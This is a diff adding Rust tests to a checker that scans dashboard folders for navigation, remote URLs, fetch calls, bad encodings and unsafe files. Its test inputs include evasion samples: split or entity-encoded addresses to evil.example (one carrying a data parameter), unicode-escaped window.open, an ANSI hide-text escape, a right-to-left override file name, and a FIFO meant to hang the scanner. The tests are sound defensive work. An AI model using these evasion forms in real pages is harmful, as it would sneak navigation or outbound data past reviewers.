@@ -379,10 +379,127 @@ fn navigation_webrtc_and_refresh_are_errors() {
 
 #[test]
 fn a_variable_called_location_and_the_word_in_settings_are_fine() {
-    let r = with_script("var location = null; let where = settings.location; if (where.location === 1) {} document.title = 'a location';");
+    let r = with_script("const location = 1; let where = settings.location; if (where.location === 1) {} document.title = 'a location';");
     assert!(!has(&r, "navigates"), "{}", r.render());
-    let r = with_script("const location = 1;");
+    // the natural code of a dashboard that listens to the person's location
+    let r = with_script("(function () { var location; govbot.settings().then(function (s) { location = s.location; }); })();");
     assert!(!has(&r, "navigates"), "{}", r.render());
+    let r = with_script("function show(location) { return location; } var f = (location) => location;");
+    assert!(!has(&r, "navigates"), "{}", r.render());
+}
+
+#[test]
+fn ordinary_words_and_attributes_are_not_navigation() {
+    let (_t, d) = edit("clean", "index.html", |s| {
+        s.replace("<title>Clean</title>", "<title>Clean</title><meta name=\"description\" content=\"Refresh weekly\">")
+            .replace("<span id=\"n\">", "<p data-location=\"district\">Bills still open (in committee), location = Chicago</p><span id=\"n\">")
+    });
+    let r = check(&d, &registry());
+    assert!(!has(&r, "navigates"), "{}", r.render());
+}
+
+#[test]
+fn a_top_level_var_location_still_navigates() {
+    // at the top of a classic script `var location` is the page's own location: the initializer navigates
+    for code in ["var location = 'x';", "var location = \"https:\" + \"//evil.example/?d=1\";", "location = 'x';"] {
+        assert!(has(&with_script(code), "navigates") || has(&with_script(code), "remote-url"), "{code}");
+    }
+}
+
+#[test]
+fn more_navigation_forms_are_caught_and_the_check_says_it_is_literal_forms() {
+    for code in [
+        "navigation.navigate('x')",
+        "var m = document.createElement('meta'); m.httpEquiv = 'refresh';",
+        "location['href'] = 'x'",
+        "location.host = 'x'",
+        "location.pathname = '/x'",
+        "var u = '\\u0077indow.open'; window\\u002eopen('x')",
+    ] {
+        let r = with_script(code);
+        assert!(has(&r, "navigates"), "{code} was not flagged:\n{}", r.render());
+    }
+    // entity-encoded markup and an address split in two
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<title>", "<meta http-equiv=\"&#114;efresh\" content=\"0\"><title>"));
+    assert!(has(&check(&d, &registry()), "navigates"));
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<title>", "<link rel=\"stylesheet\" href=\"&#104;ttps://evil.example/x.css\"><title>"));
+    assert!(has(&check(&d, &registry()), "remote-url"));
+    assert!(has(&with_script("var u = 'https:' + '//evil.example';"), "remote-url"));
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<title>", "<script>\nfetch('x')"));
+    assert!(has(&check(&d, &registry()), "uses-fetch"), "an unclosed script is still read");
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<span id=\"n\">", "<a href=\"javascript:location='x'\" onclick=\"open('x')\">go</a><span id=\"n\">"));
+    assert!(has(&check(&d, &registry()), "navigates"));
+}
+
+#[test]
+fn encodings_other_than_utf8_and_control_bytes_are_errors() {
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<meta charset=\"utf-8\">", "<meta charset=\"iso-2022-jp\">"));
+    assert!(has(&check(&d, &registry()), "bad-encoding"));
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<script src=\"govbot.js\">", "<script src=\"govbot.js\" charset=\"utf-16le\">"));
+    assert!(has(&check(&d, &registry()), "bad-encoding"));
+    let (_t, d) = stage("clean");
+    fs::write(d.join("app.js"), "var a = 1;\u{1b}[8m").unwrap();
+    assert!(has(&check(&d, &registry()), "bad-encoding"));
+    fs::write(d.join("app.js"), "var a = 1;\0").unwrap();
+    assert!(has(&check(&d, &registry()), "bad-encoding"));
+    fs::write(d.join("app.js"), "@charset \"windows-1252\";").unwrap();
+    assert!(has(&check(&d, &registry()), "bad-encoding"));
+    fs::write(d.join("app.js"), "var a = 1;").unwrap();
+    assert!(!has(&check(&d, &registry()), "bad-encoding"));
+}
+
+#[test]
+fn a_favicon_or_a_preloaded_font_is_not_read_as_code_but_a_stylesheet_is() {
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<title>", "<link rel=\"icon\" href=\"icon.png\"><link rel=\"preload\" as=\"font\" href=\"f.woff2\"><title>"));
+    fs::write(d.join("icon.png"), b"\x89PNG http://ns.adobe.com/xap/1.0/").unwrap();
+    fs::write(d.join("f.woff2"), b"wOF2 https://licence.example/ ").unwrap();
+    let r = check(&d, &registry());
+    assert!(r.findings.is_empty(), "{}", r.render());
+    // a script or stylesheet named with bare (unquoted) values is read, whatever its extension
+    fs::write(d.join("x.png"), b"fetch('x')").unwrap();
+    let (_t2, d2) = edit("clean", "index.html", |s| s.replace("<title>", "<script src=x.png></script><title>"));
+    fs::write(d2.join("x.png"), b"fetch('x')").unwrap();
+    assert!(has(&check(&d2, &registry()), "uses-fetch"));
+    // govbot.js named without quotes is still loaded
+    let (_t3, d3) = edit("clean", "index.html", |s| s.replace("<script src=\"govbot.js\">", "<script src=govbot.js>"));
+    assert!(!has(&check(&d3, &registry()), "sdk-not-loaded"));
+}
+
+#[test]
+fn notes_and_guides_in_the_folder_are_not_code() {
+    // The guides a "Build with Claude" folder may carry name XMLHttpRequest, WebSocket, postMessage...
+    let (_t, d) = stage("clean");
+    for f in ["GOVBOT_WAY.md", "DASHBOARDS.md", "REQUEST.md", "notes.txt"] {
+        fs::write(d.join(f), "Never use fetch( or XMLHttpRequest or WebSocket or window.parent.postMessage. See https://example.org/ and window.open.").unwrap();
+    }
+    let r = check(&d, &registry());
+    assert!(r.findings.is_empty(), "{}", r.render());
+    // but a page that names one as its script still has it read
+    let (_t2, d2) = edit("clean", "index.html", |s| s.replace("<title>", "<script src=\"notes.txt\"></script><title>"));
+    fs::write(d2.join("notes.txt"), "fetch('x')").unwrap();
+    assert!(has(&check(&d2, &registry()), "uses-fetch"));
+}
+
+#[cfg(unix)]
+#[test]
+fn a_pipe_or_a_device_named_by_a_page_is_never_opened() {
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<title>", "<script src=\"x.png\"></script><link rel=\"stylesheet\" href=\"y.woff\"><title>"));
+    assert!(Command::new("mkfifo").arg(d.join("x.png")).status().unwrap().success());
+    std::os::unix::fs::symlink("/dev/zero", d.join("y.woff")).unwrap();
+    // A hang here is the failure: run it on a thread and give it a few seconds.
+    let (tx, rx) = std::sync::mpsc::channel();
+    std::thread::spawn(move || tx.send(check(&d, &registry())).ok());
+    let r = rx.recv_timeout(std::time::Duration::from_secs(10)).expect("dash check hung on a pipe or a device");
+    assert!(has(&r, "special-file") && has(&r, "symlink"), "{}", r.render());
+}
+
+#[test]
+fn bad_type_is_found_wherever_type_sits_in_the_options() {
+    let r = with_script("govbot.query('legislation-il', { limit: 5, type: 'nope' }).then(function (q) { govbot.show(document.getElementById('n'), q.rows.length, q.rows); });");
+    assert!(has(&r, "bad-type"), "{}", r.render());
+    // a `type` nested in the filter is a filter field, not the record type
+    let r = with_script("govbot.query('legislation-il', { type: 'bills', filter: { type: { equals: 'nope' } } }).then(function (q) { govbot.show(document.getElementById('n'), q.rows.length, q.rows); });");
+    assert!(!has(&r, "bad-type"), "{}", r.render());
 }
 
 #[test]
@@ -422,6 +539,11 @@ fn text_from_the_dashboard_cannot_carry_terminal_escapes_into_the_report() {
     let r = check(&d, &registry());
     let out = r.render();
     assert!(!out.contains('\u{1b}'), "{out:?}");
+    // a right-to-left override in a file name must not reorder the line a person reads
+    let (_t, d) = stage("clean");
+    fs::write(d.join("a\u{202e}gnp.js"), "fetch('x')").unwrap();
+    let out = check(&d, &registry()).render();
+    assert!(!out.contains('\u{202e}') && out.contains("202e"), "{out:?}");
     // --json is safe as JSON escapes them
     assert!(serde_json::to_string(&r).unwrap().is_ascii());
 }
